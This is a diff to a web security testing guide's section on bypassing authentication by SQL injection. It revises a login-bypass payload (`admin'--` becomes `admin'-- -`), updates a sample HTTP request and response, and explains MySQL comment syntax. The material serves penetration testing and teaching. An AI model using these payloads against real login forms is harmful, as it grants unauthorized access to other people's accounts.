@@ -75,17 +75,17 @@ In the following figure, values inside cookies change only partially, so it's po
 
 SQL Injection is a widely known attack technique. This section is not going to describe this technique in detail as there are several sections in this guide that explain injection techniques beyond the scope of this section.
 
-If the application builds its login query by concatenating the input, such as `SELECT id FROM users WHERE username = '$username' AND password = '$hash'`, a username of `admin'--` comments out the password check and logs in as `admin`:
+If the application builds its login query by concatenating the input, such as `SELECT id FROM users WHERE username = '$username' AND password = '$hash'`, a username of `admin'-- -` comments out the password check and logs in as `admin`:
 
 ```http
 POST /login HTTP/1.1
 Host: www.example.com
 User-Agent: curl/8.5.0
 Accept: */*
-Content-Length: 37
+Content-Length: 41
 Content-Type: application/x-www-form-urlencoded
 
-username=admin%27--&password=anything
+username=admin%27--%20-&password=anything
 
 HTTP/1.1 302 Found
 Server: nginx/1.24.0 (Ubuntu)
@@ -101,7 +101,7 @@ Pragma: no-cache
 Location: /account
 ```
 
-The same request with the username `admin` returns `401 Unauthorized`. MySQL needs a space after `--`, so use `admin'-- -` or `admin'#` there. See [Testing for SQL Injection](../11-Injection/01-SQL_Injection.md) for other payloads and techniques.
+The same request with the username `admin` returns `401 Unauthorized`. The space after `--` matters: MySQL treats `--` as a comment only when whitespace follows it (`admin'#` works too). See [Testing for SQL Injection](../11-Injection/01-SQL_Injection.md) for other payloads and techniques.
 
 ### PHP Loose Comparison
 
